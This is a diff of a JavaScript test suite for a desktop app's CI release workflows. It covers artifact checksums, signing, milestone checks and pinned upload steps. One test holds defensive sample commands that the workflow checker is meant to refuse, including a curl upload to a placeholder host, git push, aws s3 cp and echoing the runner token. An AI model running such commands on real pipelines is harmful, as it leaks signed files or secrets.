+      python3 - "$3" <<'PY'
+import hashlib, json, os, plistlib, sys
+from pathlib import Path
+from test_owner_test_parts import make_parts
+from source_cli import PIN, owner_version
+parts, _ = make_parts(Path(sys.argv[1]).parent)
+app = parts / "ModelPlan.app/Contents"
+sha = os.environ["SHA"]
+version = owner_version(json.loads(Path(PIN).read_text())["version"], sha)
+helper = app / "Helpers/modelplan"
+helper.parent.mkdir()
+helper.write_text("#!/bin/sh\\necho modelplan " + version + "\\n")
+helper.chmod(0o755)
+(app / "MacOS/ModelPlan").chmod(0o755)
+digest = hashlib.sha256(helper.read_bytes()).hexdigest()
+(app / "Resources/modelplan.sha256").write_text(digest)
+info = app / "Info.plist"
+info.write_bytes(plistlib.dumps(dict(plistlib.loads(info.read_bytes()), CFBundleExecutable="ModelPlan",
+    ModelPlanPublicSource=sha, ModelPlanBundledHelperSHA256=digest)))
+parts.rename(sys.argv[1])
+PY
+      if [[ -n "$FIXTURE" ]]; then cp -R "$FIXTURE/$FILE" "$3/ModelPlan.app/Contents/Resources/"; fi
+    }
+    python3() {
+      case "$1" in
+        *source_cli.py) [[ "$5" == "$SHA" ]] ;;
+        *walkthrough.py)
+          command python3 - "$@" <<'PY'
+import os, sys
+from walkthrough import read_bundle, check_bundle
+args = sys.argv[1:]
+info = read_bundle(args[args.index("--app")+1])
+assert info["ModelPlanOwnerTestBuild"] and not check_bundle(info, args[args.index("--source-sha")+1])
+assert info["ModelPlanPublicSource"] == os.environ["SHA"]
+PY
+          echo "$LEG" >> "$TRACE"
+          [[ "$FAIL" != "$LEG" ]] ;;
+        *) command python3 "$@" ;;
+      esac
+    }
+    export -f gh git codesign find ditto bash python3
+  `;
+  const run = (temp, script, extra = {}, status = 0) => {
+    const env = { ...process.env, PYTHONDONTWRITEBYTECODE: "1", GITHUB_WORKSPACE: root, RUNNER_TEMP: temp,
+      GITHUB_ENV: path.join(temp, "env"), GITHUB_OUTPUT: path.join(temp, "out"), GITHUB_STEP_SUMMARY: path.join(temp, "sum"),
+      PYTHONPATH: [path.join(root, "desktop/native/tools/distribution"), path.join(root, "desktop/native/verification/walkthrough")].join(":"),
+      SHA: sha, TRACE: path.join(dir, "trace"), FAIL: "", FIXTURE: "", ...extra };
+    const result = spawnSync("bash", ["-c", doubles + script], { cwd: root, env, encoding: "utf8" });
+    assert.equal(result.status, status, result.stderr + result.stdout);
+  };
+  const read = file => fs.readFileSync(file, "utf8").trim().split("\n");
+  const matrix = jobs.walkthrough.strategy.matrix.include;
+  for (const event of ["schedule", "workflow_dispatch"]) {
+    const producer = fs.mkdtempSync(path.join(dir, "producer-"));
+    fs.writeFileSync(path.join(dir, "trace"), "");
+    run(producer, jobs.resolve.steps[0].run, { GITHUB_EVENT_NAME: event, GITHUB_REPOSITORY: "modelplan/modelplan",
+      GITHUB_SHA: event === "schedule" ? sha : "b".repeat(40), SUBJECT_REF: event === "schedule" ? sha : "candidate" });
+    assert.ok(read(path.join(producer, "out")).includes("sha=" + sha));
+    run(producer, jobs.package.steps.find(s => s.id === "archive").run);
+    const zip = path.join(producer, "parts.zip");
+    const outputs = Object.fromEntries(read(path.join(producer, "out")).map(line => line.split("=")));
+    // Recreate the rejected upload, including its modes file, from a real assembled fixture.
+    const fixture = fs.mkdtempSync(path.join(dir, "runnable-"));
+    run(fixture, `tool=desktop/native/tools/distribution/owner_test_parts.py
+      python3 "$tool" assemble --parts "$PARTS" --output "$RUNNER_TEMP/app"
+      cd "$RUNNER_TEMP/app"
+      find ModelPlan.app -print > modes
+      tar -cf "$RUNNER_TEMP/app.tar" ModelPlan.app modes
+      cp -R "$PARTS/Cockpit" .
+      rm modes
+      python3 "$GITHUB_WORKSPACE/$tool" check-parts --parts .`, { PARTS: path.join(producer, "parts") }, 1);
+    assert.ok(fs.existsSync(path.join(fixture, "app.tar")));
+    const verify = command("Verify the transferred parts");
+    const rejected = fs.mkdtempSync(path.join(dir, "reject-"));
+    const archive = path.join(rejected, "parts.zip");
+    fs.copyFileSync(path.join(fixture, "app.tar"), archive);
+    const checksum = spawnSync("shasum", ["-a", "256", archive], { encoding: "utf8" }).stdout.split(" ")[0];
+    run(rejected, verify, { CHECKSUM: checksum, MODES: outputs.modes, DOWNLOAD_START: "0" }, 1);
+    assert.equal(fs.existsSync(path.join(rejected, "parts")), false);
+    for (const file of ["app.tar", "ModelPlan.app"]) {
+      const nested = fs.mkdtempSync(path.join(dir, "nested-"));
+      const build = jobs.package.steps.find(s => s.id === "archive").run;
+      run(nested, build, { FIXTURE: path.join(fixture, file === "app.tar" ? "" : "app"), FILE: file }, 1);
+      assert.ok(fs.existsSync(path.join(nested, "parts/ModelPlan.app/Contents/Resources", file)));
+      assert.equal(fs.existsSync(path.join(nested, "parts.zip")), false);
+    }
+    assert.deepEqual(read(path.join(dir, "trace")), [sha, sha, sha]);
+    fs.writeFileSync(path.join(dir, "trace"), sha + "\n");
+    const leg = (m, retry, fail) => {
+      const temp = fs.mkdtempSync(path.join(dir, "leg-"));
+      if (retry) run(temp, command("Rebuild expired parts for this leg only"));
+      else {
+        fs.copyFileSync(zip, path.join(temp, "parts.zip"));
+        run(temp, command("Verify the transferred parts"), { CHECKSUM: outputs.checksum, MODES: outputs.modes, DOWNLOAD_START: "0" });
+      }
+      run(temp, command("Assemble and verify the local app"));
+      assert.match(read(path.join(temp, "signatures")).at(-1), /--verify --deep --strict .*local-app\/ModelPlan.app$/);
+      run(temp, command("Walk the app"), { APP: read(path.join(temp, "env"))[0].slice(4), LEG: m.leg, PROFILE: m.profile,
+        LANGUAGE: m.language, FINISH: m.finish ?? "", FAIL: fail ? m.leg : "" }, fail ? 1 : 0);
+    };
+    for (const m of matrix) leg(m, false, m.leg === "synthetic");
+    fs.unlinkSync(zip);
+    leg(matrix[0], true, false);
+    assert.deepEqual(read(path.join(dir, "trace")), [sha, ...matrix.map(m => m.leg), sha, "synthetic"]);
+  }
+});
+
+product.test("#4229: a corrupt walkthrough archive stops before extraction", { skip: !HAVE_YAML }, (t) => {
+  const text = fs.readFileSync(new URL("../../.github/workflows/test-build-walkthrough.yml", import.meta.url), "utf8");
+  const { steps } = parseWorkflowYaml(text).doc.jobs.walkthrough;
+  const verify = steps.find(s => s.name === "Verify the transferred parts");
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "walk-package-"));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  fs.writeFileSync(path.join(dir, "parts.zip"), "corrupted");
+  const result = spawnSync("bash", ["-c", verify.run], {
+    env: { PATH: process.env.PATH, RUNNER_TEMP: dir, GITHUB_STEP_SUMMARY: path.join(dir, "summary"),
+      DOWNLOAD_START: "0", CHECKSUM: "0".repeat(64) },
+    encoding: "utf8",
+  });
+  assert.equal(result.status, 1, result.stderr);
+  assert.match(result.stdout, /parts\.zip: FAILED/);
+  assert.equal(fs.existsSync(path.join(dir, "parts")), false);
 });
 
 test("owner builds and walkthroughs verify the engine built from the selected commit (#3541)", { skip: !HAVE_YAML && "PyYAML unavailable" }, () => {
@@ -2133,11 +2437,13 @@ test("owner builds and walkthroughs verify the engine built from the selected co
   }
   const steps = read("test-build-walkthrough");
   assert.ok(!steps.some(step => step.run?.includes("gh run download") || step.run?.includes("native-app-test-")));
-  const pack = steps.find(step => step.run?.includes("source_cli.py"));
+  const pack = steps.find(step => step.id === "archive");
   assert.equal(pack.env.SHA, "${{ needs.resolve.outputs.sha }}");
   assert.equal(pack["working-directory"], "subject");
   assert.equal(pack.if, undefined);
-  assert.match(pack.run, /source_cli.py"[\s\S]*--sha "\$SHA"[\s\S]*--owner-test[\s\S]*--source-sha "\$SHA"/);
+  assert.match(pack.run, /build-parts\.sh"/);
+  const script = fs.readFileSync(new URL("../../desktop/native/verification/walkthrough/build-parts.sh", import.meta.url), "utf8");
+  assert.match(script, /source_cli.py"[\s\S]*--sha "\$SHA"[\s\S]*--owner-test-parts[\s\S]*--source-sha "\$SHA"/);
   assert.ok(steps.findIndex(s => s.uses === pin) < steps.indexOf(pack));
 });
 
@@ -2413,12 +2719,12 @@ test("#3059: a main commit without full train proof is refused", { skip: !HAVE_Y
   }
 });
 
-test("#3147: an unproven required route or an unfinished milestone refuses a candidate on either channel, never an owner test build", { skip: !HAVE_YAML }, (t) => {
+test("#3147: an unproven required route refuses a candidate on either channel, never an owner test build", { skip: !HAVE_YAML }, (t) => {
   const { candidate, one, doc } = releaseWorld(t);
   for (const channel of ["beta", "stable"]) {
     const r = candidate(one.merge, { routes: 1, channel });
     assert.ok(!r.ok, channel);
-    assert.match(r.text, new RegExp(`::error::${one.merge} is no release candidate: a required subscription route has no proof or the milestone is not finished`));
+    assert.match(r.text, new RegExp(`::error::${one.merge} is no release candidate: a required subscription route has no proof \\(named above\\)`));
     assert.deepEqual([r.calls.at(-1), r.output], [`node scripts/train/candidate-routes.mjs --sha ${one.merge} --version 1.2.3-beta.6`, ""]);
   }
   // The milestone and what is open in it are read with the workflow token.
@@ -2836,9 +3142,8 @@ test("D665 (sealed-owner-test): no dependency install beside a secret, owner tes
   // (2) Owner test runs upload only the checked parts: any other artifact, a parts upload without its check (or with a
   // check that may fail open), under another name or guard, or from the environment job is refused.
   const plainGuard = "        if: ${{ !inputs.owner_test }}\n        with:\n          name: modelplan-macos-release-unsigned\n";
-  const signedGuard = "        if: ${{ !inputs.owner_test }}\n        with:\n          name: modelplan-macos-developer-id\n";
   const partsGuard = "        if: ${{ inputs.owner_test }}\n        with:\n          name: modelplan-macos-owner-test-parts\n";
-  assert.ok(real.includes(plainGuard) && real.includes(signedGuard) && real.includes(partsGuard));
+  assert.ok(real.includes(plainGuard) && real.includes(partsGuard));
   const partsStep = real.match(/\n      - name: Check and archive the owner test parts[^\n]*\n[^]*?\n      - uses: /)[0];
   const sealedUpload = "      - uses: actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02 # v4\n        if: ${{ inputs.owner_test }}\n        with:\n          name: modelplan-macos-owner-test-sealed\n          path: ${{ runner.temp }}/sealed/x.sealed\n";
   const signedPartsUpload = "      - uses: actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02 # v4\n        if: ${{ inputs.owner_test }}\n        with:\n          name: modelplan-macos-owner-test-parts\n          path: ${{ runner.temp }}/signed-artifact/\n";
@@ -2857,7 +3162,6 @@ test("D665 (sealed-owner-test): no dependency install beside a secret, owner tes
     real.replace(plainGuard, plainGuard.replace("!inputs.owner_test", "!inputs.owner_test || inputs.updater")),
     real.replace(plainGuard, plainGuard.replace("!inputs.owner_test", "inputs.owner_test")),
     real.replace(plainGuard, plainGuard.replace("!inputs.owner_test", "!inputs.owner_tests")),
-    real.replace(signedGuard, signedGuard.replace("        if: ${{ !inputs.owner_test }}\n", "")),
   ]) { assert.notEqual(b, real); assert.ok(has(b, /during an owner test run/), b.length); }
   // A guard written as a longer conjunction still counts as release-only.
   assert.ok(!has(real.replace(plainGuard, plainGuard.replace("!inputs.owner_test", "!inputs.owner_test && inputs.updater")), /during an owner test run/));
@@ -2879,16 +3183,166 @@ test("D665 (sealed-owner-test): no dependency install beside a secret, owner tes
     real.replace(deliver, deliver.replace(tokenLine, tokenLine + "          MACOS_TEAM_ID: ${{ secrets.MACOS_TEAM_ID }}\n")),
     real.replace(signStart, signStart + "      - name: early\n        if: ${{ inputs.owner_test }}\n        env:\n          T: ${{ secrets.OWNER_TEST_RELEASE_TOKEN }}\n        run: true\n"),
   ]) { assert.notEqual(b, real); assert.ok(has(b, /OWNER_TEST_RELEASE_TOKEN only in the env/), b.length); }
-  // (5) An owner test receipt cannot reach the feed job: it must not run for owner_test, and it may download only
-  // artifacts that exist only when owner_test is off.
+  // (5) An owner test receipt cannot reach the feed job: it must not run for owner_test, and it may download no artifact.
   const feedIf = "&& inputs.updater && !inputs.owner_test }}\n";
   assert.ok(real.includes(feedIf));
   for (const b of [
     real.replace(feedIf, "&& inputs.updater }}\n"),
     real.replace(feedIf, "&& (inputs.updater || !inputs.owner_test) }}\n"),
-    real.replace("          name: modelplan-macos-developer-id\n          path: ${{ runner.temp }}/signed-artifact\n", "          name: modelplan-macos-owner-test-parts\n          path: ${{ runner.temp }}/signed-artifact\n"),
-    real.replace(signedGuard, signedGuard.replace("        if: ${{ !inputs.owner_test }}\n", "        if: ${{ always() }}\n")),
-  ]) { assert.notEqual(b, real); assert.ok(has(b, /feed job|during an owner test run/), b.length); }
+    ...["modelplan-macos-owner-test-parts", "modelplan-macos-release-unsigned"].map((name) =>
+      real.replace(feedStart, feedStart + `      - uses: actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093 # v4\n        with:\n          name: ${name}\n`)),
+  ]) { assert.notEqual(b, real); assert.ok(has(b, /the feed job/), b.length); }
+});
+
+test("#4337: a signed file leaves the runner only by the pinned steps; any other upload is refused", { skip: !HAVE_YAML }, () => {
+  const real = fs.readFileSync(MACOS_RELEASE_PATH, "utf8");
+  const found = (doc) => macosReleaseProblems(JSON.stringify(doc), MACOS_RELEASE_PATH).filter((p) => p.endsWith("(#4337)"));
+  assert.deepEqual(found(parseWorkflowYaml(real).doc), []);
+  const refused = (why, change, want) => {
+    const doc = parseWorkflowYaml(real).doc;
+    change(doc.jobs);
+    assert.ok(found(doc).some((p) => want.test(p)), why + ": " + found(doc).join("\n"));
+  };
+  const upload = (name, path, action = "actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02") => ({ if: "${{ !inputs.owner_test }}", uses: action, with: { name, path } });
+  const signed = "${{ runner.temp }}/signed-artifact/", listed = /uploads an artifact that is not listed/;
+  refused("the artifact of before", (j) => j.sign.steps.push(upload("modelplan-macos-developer-id", signed)), listed);
+  refused("no name", (j) => j.sign.steps.push(upload(undefined, signed)), listed);
+  refused("a listed name in the sign job", (j) => j.sign.steps.push(upload("modelplan-macos-release-unsigned", "${{ runner.temp }}/unsigned/ModelPlan-arm64-unsigned.zip")), listed);
+  refused("the whole update folder, archive included", (j) => { j.feed.steps.find((s) => s.with?.name === "modelplan-macos-update-signed").with.path = "${{ runner.temp }}/update-artifact/"; }, listed);
+  refused("the archive beside the feeds", (j) => { j.feed.steps.find((s) => s.with?.name === "modelplan-macos-update-signed").with.path += "${{ runner.temp }}/update-artifact/*.zip\n"; }, listed);
+  refused("another spelling of the action", (j) => j.sign.steps.push(upload("x", signed, "Actions/Upload-Artifact@v4")), /may not run the action/);
+  for (const action of ["actions/cache/save@v4", "actions/upload-pages-artifact@v3", "softprops/action-gh-release@v2", "./.github/actions/send"])
+    refused(action, (j) => j.sign.steps.push({ uses: action, with: { path: signed } }), /may not run the action/);
+  for (const id of ["sign", "feed"]) for (const run of [
+    'gh release create x "$RUNNER_TEMP/signed-artifact/ModelPlan-arm64.zip" -R "$GITHUB_REPOSITORY"',
+    "gh release \\\n  upload x y", "gh gist create x", "gh api repos/x/y/releases --method POST", "gh api repos/x/y/contents/z -f content=@x",
+    "curl -T x https://example.invalid", "curl https://uploads.github.com/x", "git push origin x", "aws s3 cp x s3://y", 'echo "$ACTIONS_RUNTIME_TOKEN"',
+  ]) refused(id + ": " + run, (j) => j[id].steps.push({ name: "Send", run }), /only in a pinned step, not in "Send"/);
+  // Each pinned step is whole: a changed guard, value or script, a second copy or a missing step is refused.
+  assert.deepEqual(Object.keys(PINNED_STEPS), ["deliver-candidate", "deliver-owner-test", "milestone", "proven", "draft"]);
+  for (const [stepId, [id]] of Object.entries(PINNED_STEPS)) {
+    const edit = (change) => (j) => { const steps = j[id].steps; change(steps[steps.findIndex((s) => s.id === stepId)], steps); };
+    refused(stepId + ": script", edit((s) => { s.run = s.run.replace("exit 1", "exit 0"); }), /changed the pinned step/);
+    refused(stepId + ": value", edit((s) => { s.env.GH_TOKEN = "x"; }), /changed the pinned step/);
+    refused(stepId + ": guard", edit((s) => { s.if = "${{ always() }}"; }), /changed the pinned step/);
+    refused(stepId + ": may fail", edit((s) => { s["continue-on-error"] = true; }), /changed the pinned step/);
+    refused(stepId + ": gone", edit((s, steps) => steps.splice(steps.indexOf(s), 1)), /must have the step .*, once/);
+    refused(stepId + ": twice", edit((s, steps) => steps.push(structuredClone(s))), /must have the step .*, once/);
+  }
+  refused("digests from elsewhere", (j) => { j.sign.outputs.archive_sha256 = "${{ inputs.version }}"; }, /digests of the file it signed/);
+  refused("the milestone after the key", (j) => { const s = j.feed.steps; s.push(...s.splice(s.findIndex((x) => x.id === "milestone"), 1)); }, /must check the milestone, then take the proven file/);
+  refused("a key before the proven file", (j) => { const s = j.feed.steps; s.unshift(...s.splice(s.findIndex((x) => x.env?.SPARKLE_ED25519_PRIVATE_KEY), 1)); }, /must check the milestone, then take the proven file/);
+});
+
+// #4337: the pinned steps, run as written. gh answers from files, through the step's own --jq filter, and records its calls.
+function releaseStep(t) {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "release-step-"));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const bin = path.join(dir, "bin");
+  fs.mkdirSync(bin);
+  fs.writeFileSync(path.join(bin, "gh"), `#!/bin/bash
+echo "$*" >> "${dir}/calls"
+case "$*" in
+  "api --paginate "*/milestones?*) [ -z "$FAIL_MILESTONES" ] || exit 1; exec jq -r "$5" "${dir}/milestones.json";;
+  "api --paginate "*/issues?*) [ -z "$FAIL_ISSUES" ] || exit 1; exec jq -r "$5" "${dir}/issues.json";;
+  "api repos/example/private -q .private") echo "$PRIVATE";;
+  "release download "*) mkdir -p "$7"; cp "${dir}/private/"* "$7";;
+  "release create "*) ;;
+  *) echo "unexpected: $*" >&2; exit 9;;
+esac
+`, { mode: 0o755 });
+  const { jobs } = parseWorkflowYaml(fs.readFileSync(MACOS_RELEASE_PATH, "utf8")).doc;
+  return { dir, run: (id, env) => {
+    const step = jobs[PINNED_STEPS[id][0]].steps.find((s) => s.id === id);
+    for (const f of ["calls", "out", "summary"]) fs.writeFileSync(path.join(dir, f), "");
+    for (const key of Object.keys(step.env)) assert.ok(key in env, id + " binds " + key);
+    const r = spawnSync("bash", ["-e", "-c", step.run], { cwd: dir, encoding: "utf8", env: { PATH: bin + ":" + process.env.PATH, RUNNER_TEMP: dir, GITHUB_REPOSITORY: "modelplan/modelplan",
+      GITHUB_RUN_ID: "7", GITHUB_RUN_ATTEMPT: "1", GITHUB_WORKSPACE: dir, GITHUB_OUTPUT: path.join(dir, "out"), GITHUB_STEP_SUMMARY: path.join(dir, "summary"), ...env } });
+    const read = (f) => fs.readFileSync(path.join(dir, f), "utf8");
+    return { ok: r.status === 0, text: r.stdout + r.stderr, calls: read("calls").split("\n").filter(Boolean), output: read("out") };
+  } };
+}
+const digestOf = (data) => createHash("sha256").update(data).digest("hex");
+const PRIVATE_ENV = { GH_TOKEN: "synthetic", OWNER_TEST_RELEASE_REPO: "example/private", PRIVATE: "true" };
+
+test("#4337: the commit of a private candidate is refused for publication while an issue of its milestone is open", { skip: !HAVE_YAML }, (t) => {
+  const { dir, run } = releaseStep(t);
+  const at = (milestones, open, over = {}) => {
+    fs.writeFileSync(path.join(dir, "milestones.json"), JSON.stringify(milestones));
+    fs.writeFileSync(path.join(dir, "issues.json"), JSON.stringify(open));
+    return run("milestone", { GH_TOKEN: "synthetic", SOURCE_COMMIT: "a".repeat(40), VERSION: "1.0.0-beta.7", ...over });
+  };
+  const m = (over) => ({ number: 3, title: "beta.7", open_issues: 0, closed_issues: 4, ...over });
+  const pull = { number: 13, pull_request: {} };
+  const done = at([m({ title: "beta.6", open_issues: 9 }), m()], []);
+  assert.ok(done.ok, done.text);
+  assert.match(done.calls[1], /issues\?state=open&milestone=3&/);
+  assert.ok(at([m({ open_issues: 1 })], [pull]).ok, "an open pull request is no open issue");
+  assert.ok(at([m({ title: "1.0.0" })], [], { VERSION: "1.0.0" }).ok);
+  for (const [why, milestones, open, says, over] of [
+    ["open issues", [m({ open_issues: 3 })], [{ number: 12 }, pull, { number: 14 }], "has open issues: #12, #14"],
+    ["one open issue the counter missed", [m()], [{ number: 12 }], "has open issues: #12"],
+    ["no milestone", [m({ title: "beta.6" })], [], "does not exist"],
+    ["an empty milestone", [m({ closed_issues: 0 })], [], "is empty"],
+    ["a milestone without counts", [{ number: 3, title: "beta.7" }], [], "cannot be read"],
+    ["a list that is too short", [m({ open_issues: 2 })], [pull], "was not read completely: 1 of 2 open items"],
+    ["unreadable milestones", [m()], [], "cannot be read", { FAIL_MILESTONES: "1" }],
+    ["an unreadable list", [m()], [], "cannot be read", { FAIL_ISSUES: "1" }],
+  ]) {
+    const r = at(milestones, open, over);
+    assert.ok(!r.ok, why);
+    assert.ok(r.text.includes(`::error::${"a".repeat(40)} may not be published yet: milestone beta.7 ${says};`), why + ": " + r.text);
+  }
+});
+
+test("#4337: the signed candidate goes to the private repository only, with the digests of the notarized files", { skip: !HAVE_YAML }, (t) => {
+  const { dir, run } = releaseStep(t);
+  fs.mkdirSync(path.join(dir, "signed-artifact"));
+  for (const [name, data] of [["ModelPlan-arm64.zip", "signed"], ["build-receipt.json", "{}"], ["SHA256SUMS", "x"]]) fs.writeFileSync(path.join(dir, "signed-artifact", name), data);
+  const env = { ...PRIVATE_ENV, SOURCE_COMMIT: "a".repeat(40), VERSION: "1.0.0-beta.7", CHANNEL: "beta", BUILD: "10" };
+  const sent = run("deliver-candidate", env);
+  assert.ok(sent.ok, sent.text);
+  assert.equal(sent.output, `tag=release-candidate-7-1\narchive_sha256=${digestOf("signed")}\nreceipt_sha256=${digestOf("{}")}\n`);
+  assert.match(sent.calls.at(-1), /^release create release-candidate-7-1 ModelPlan-arm64\.zip build-receipt\.json SHA256SUMS -R example\/private --draft /);
+  for (const over of [{ PRIVATE: "false" }, { PRIVATE: "" }, { OWNER_TEST_RELEASE_REPO: "modelplan/modelplan" }, { OWNER_TEST_RELEASE_REPO: "" }, { GH_TOKEN: "" }]) {
+    const r = run("deliver-candidate", { ...env, ...over });
+    assert.ok(!r.ok && !r.calls.some((c) => c.startsWith("release ")) && r.output === "", JSON.stringify(over));
+  }
+});
+
+test("#4337: publishing takes exactly the proven file; one changed byte is refused", { skip: !HAVE_YAML }, (t) => {
+  const { dir, run } = releaseStep(t);
+  const proven = { "ModelPlan-arm64.zip": "signed archive", "build-receipt.json": "{}" };
+  const env = { ...PRIVATE_ENV, CANDIDATE_TAG: "release-candidate-7-1", PROVEN_ARCHIVE_SHA256: digestOf(proven["ModelPlan-arm64.zip"]), PROVEN_RECEIPT_SHA256: digestOf("{}") };
+  const take = (files, over = {}) => {
+    for (const d of ["private", "signed-artifact"]) fs.rmSync(path.join(dir, d), { recursive: true, force: true });
+    fs.mkdirSync(path.join(dir, "private"));
+    for (const [name, data] of Object.entries({ ...proven, ...files })) if (data !== null) fs.writeFileSync(path.join(dir, "private", name), data);
+    return run("proven", { ...env, ...over });
+  };
+  const same = take({});
+  assert.ok(same.ok, same.text);
+  assert.match(same.calls[0], /^release download release-candidate-7-1 -R example\/private /);
+  for (const [name, data] of [["ModelPlan-arm64.zip", "signed archivf"], ["build-receipt.json", "[]"]]) {
+    const r = take({ [name]: data });
+    assert.ok(!r.ok);
+    assert.ok(r.text.includes(`::error::${name} of release-candidate-7-1 is not the proven file: its SHA-256 is ${digestOf(data)}`), r.text);
+  }
+  assert.ok(!take({ "ModelPlan-arm64.zip": null }).ok, "a missing archive");
+  assert.ok(!take({}, { PROVEN_ARCHIVE_SHA256: "" }).ok, "no digest handed on");
+  // The last step compares once more what it puts into the draft of this repository.
+  fs.mkdirSync(path.join(dir, "update-artifact"), { recursive: true });
+  const archive = "ModelPlan-1.0.0-beta.7-10-arm64.zip";
+  const draft = (data) => {
+    fs.writeFileSync(path.join(dir, "update-artifact", archive), data);
+    return run("draft", { GH_TOKEN: "synthetic", PROVEN_ARCHIVE_SHA256: env.PROVEN_ARCHIVE_SHA256, VERSION: "1.0.0-beta.7", CHANNEL: "beta", ARCHIVE: archive, BUILD: "10", SOURCE_COMMIT: "a".repeat(40) });
+  };
+  const made = draft("signed archive");
+  assert.ok(made.ok, made.text);
+  assert.match(made.calls[0], /^release create macos-v1\.0\.0-beta\.7-b10 .* -R modelplan\/modelplan --draft /);
+  const changed = draft("signed archivf");
+  assert.ok(!changed.ok);
+  assert.deepEqual(changed.calls, []);
 });
 
 test("#1594 / D665: desktop.yml never uploads its packaged app during an owner test run", () => {
